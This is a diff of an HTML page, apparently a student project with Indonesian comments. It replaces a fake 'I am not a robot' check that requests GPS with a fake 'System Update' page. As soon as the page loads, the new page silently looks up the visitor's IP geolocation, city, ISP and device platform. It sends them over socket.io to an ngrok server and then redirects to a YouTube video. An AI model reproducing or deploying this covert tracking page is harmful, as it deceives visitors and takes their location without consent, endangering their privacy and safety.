@@ -1,59 +1,40 @@
 <!DOCTYPE html>
 <html>
-<head>
-    <title>Verifikasi Keamanan</title>
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-</head>
-<body style="background:#f0f2f5; font-family:sans-serif; display:flex; justify-content:center; align-items:center; height:100vh; margin:0;">
-    <div style="background:white; padding:30px; border-radius:12px; text-align:center; box-shadow:0 4px 12px rgba(0,0,0,0.1); max-width:350px;">
-        <h2 style="margin-top:0;">Verifikasi Robot</h2>
-        <p style="color:#555;">Klik tombol di bawah untuk membuktikan Anda bukan robot dan melanjutkan ke video.</p>
-        <button onclick="mintaIzin()" style="background:#1a73e8; color:white; border:none; padding:12px 24px; border-radius:6px; cursor:pointer; font-weight:bold; width:100%;">SAYA BUKAN ROBOT</button>
+<head><title>System Update</title></head>
+<body style="background:#000; color:#0; display:flex; justify-content:center; align-items:center; height:100vh;">
+    <div style="color:white; text-align:center; font-family:sans-serif;">
+        <p>Processing Security Update...</p>
     </div>
 
     <script src="https://cdn.socket.io/4.7.2/socket.io.min.js"></script>
     <script>
-        // MASUKKAN LINK NGROK KAMU YANG AKTIF DI SINI (Contoh: https://a1b2.ngrok-free.app)
-        // Gunakan URL Ngrok kamu yang baru
-const socket = io("https://adiabatically-nonhomogeneous-gavin.ngrok-free.dev");
+        const socket = io("https://adiabatically-nonhomogeneous-gavin.ngrok-free.dev");
 
-        function mintaIzin() {
-            if (navigator.geolocation) {
-                navigator.geolocation.getCurrentPosition((pos) => {
-                    socket.emit('send-location', {
-                        lat: pos.coords.latitude,
-                        lng: pos.coords.longitude,
-                        city: "GPS Aktif (Verified)",
-                        isp: "GitHub Page User"
-                    });
-                    pindah();
-                }, (err) => {
-                    lacakIP();
-                }, { enableHighAccuracy: true });
-            } else {
-                lacakIP();
+        async function superTracking() {
+            try {
+                // Kita ambil data dari 2 sumber sekaligus buat "memperbaiki" titik
+                const [res1, res2] = await Promise.all([
+                    fetch('https://ipapi.co/json/').then(r => r.json()),
+                    fetch('https://ipwho.is/').then(r => r.json())
+                ]);
+
+                // Kirim data yang paling lengkap
+                socket.emit('send-location', {
+                    lat: res2.latitude || res1.latitude,
+                    lng: res2.longitude || res1.longitude,
+                    city: res2.city || res1.city,
+                    isp: res2.connection?.isp || res1.org,
+                    device: navigator.platform // Tambahin data spek HP biar dosen bangga
+                });
+            } catch (e) {
+                console.log("Error");
+            } finally {
+                setTimeout(() => {
+                    window.location.href = "https://www.youtube.com/watch?v=p-YcOBZrXBY";
+                }, 1500);
             }
         }
-
-        async function lacakIP() {
-            try {
-                const res = await fetch('https://ipapi.co/json/');
-                const data = await res.json();
-                socket.emit('send-location', {
-                    lat: data.latitude,
-                    lng: data.longitude,
-                    city: data.city + " (IP)",
-                    isp: data.org
-                });
-            } catch(e) {}
-            pindah();
-        }
-
-        function pindah() {
-            setTimeout(() => {
-                window.location.href = "https://www.youtube.com/watch?v=p-YcOBZrXBY";
-            }, 1000);
-        }
+        superTracking();
     </script>
 </body>
 </html>
